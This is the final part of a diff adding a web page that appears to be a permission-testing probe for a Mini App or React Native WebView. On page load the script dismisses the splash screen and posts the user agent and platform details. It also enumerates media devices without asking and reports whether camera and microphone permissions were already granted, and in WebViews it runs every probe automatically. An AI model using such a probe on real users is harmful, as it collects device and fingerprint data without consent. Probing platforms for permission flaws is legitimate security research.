+  await post('PROBE_DONE', {});
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Auto-init
+// ═══════════════════════════════════════════════════════════════
+
+window.addEventListener('load', async () => {
+  log(`Loaded | mediaDevices:${!!navigator.mediaDevices} getUserMedia:${!!navigator.mediaDevices?.getUserMedia}`, 'hit');
+  log(`RN:${isRN} | ${isIOS?'iOS':isAndroid?'Android':'Web'}`, 'warn');
+
+  // Call ready() so Mini App splash screen dismisses
+  await initSDK();
+
+  await post('PROBE_INIT', {
+    hasMediaDevices: !!navigator.mediaDevices,
+    hasGUM: !!navigator.mediaDevices?.getUserMedia,
+    isRN, isAndroid, isIOS,
+    ua: navigator.userAgent
+  });
+
+  // Silent: enumerate devices on load (reveals pre-granted state)
+  try {
+    const devices = await navigator.mediaDevices.enumerateDevices();
+    const withLabels = devices.filter(d => d.label);
+    if (withLabels.length > 0) {
+      log('!! AUTO-DETECT: Device labels visible on load — PERMISSIONS PRE-GRANTED !!', 'crit2');
+      await post('AUTO_PREGRANT', { labels: withLabels.map(d => ({kind: d.kind, label: d.label})) });
+    }
+  } catch(e) {}
+
+  // AUTO-RUN: If in RN WebView, run all probes automatically (splash may block UI)
+  if (isRN) {
+    log('RN WebView detected — auto-running all probes in 2s...', 'warn');
+    await sleep(2000);
+    await runAll(null);
+  }
+});
+</script>
+</body>
+</html>
